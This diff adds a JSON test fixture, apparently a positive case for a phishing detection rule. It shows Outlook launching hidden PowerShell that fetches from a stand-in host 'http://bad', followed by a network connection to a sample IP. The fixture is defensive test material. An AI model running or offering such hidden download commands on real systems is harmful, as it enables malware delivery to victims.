@@ -1,0 +1,37 @@
+{
+  "name": "phishing_outcome_positive",
+  "events": [
+    {
+      "metadata": {
+        "event_type": "PROCESS_LAUNCH",
+        "timestamp": "2025-11-09T12:00:00Z"
+      },
+      "principal": {
+        "asset_id": "HOST-1",
+        "process": {
+          "parent": {
+            "file": {
+              "name": "outlook.exe"
+            }
+          },
+          "file": {
+            "name": "powershell.exe"
+          },
+          "command_line": "powershell -nop -w hidden -c Invoke-WebRequest http://bad"
+        }
+      }
+    },
+    {
+      "metadata": {
+        "event_type": "NETWORK_CONNECTION",
+        "timestamp": "2025-11-09T12:00:30Z"
+      },
+      "principal": {
+        "asset_id": "HOST-1"
+      },
+      "target": {
+        "ip": "203.0.113.99"
+      }
+    }
+  ]
+}
